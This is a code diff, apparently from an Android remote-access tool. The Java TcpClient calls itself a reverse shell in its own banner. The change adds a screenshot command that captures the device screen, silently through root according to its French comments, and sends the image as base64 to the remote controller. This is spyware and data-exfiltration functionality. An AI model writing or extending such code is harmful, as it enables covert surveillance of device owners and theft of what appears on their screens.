@@ -549,6 +549,24 @@ public class TcpClient extends Thread {
                 }
                 break;
 
+            case "screenshot":
+            case "screencap":
+                // Capture d'ecran : root silencieux (screencap), sinon repli
+                // MediaProjection avec consentement systeme sur l'appareil.
+                sendResponse("screenshot", "Capture d'ecran en cours...\n");
+                ScreenCapture.capture(context, new ScreenCapture.Callback() {
+                    @Override
+                    public void onResult(String base64, String error) {
+                        if (base64 != null && !base64.isEmpty()) {
+                            sendResponse("screenshot-image", base64);
+                        } else {
+                            sendResponse("screenshot", "Echec capture d'ecran: " +
+                                    (error == null ? "inconnu" : error) + "\n");
+                        }
+                    }
+                });
+                break;
+
             case "clear":
                 sendResponse("clear", "Hello there, welcome to reverse shell \n");
                 break;
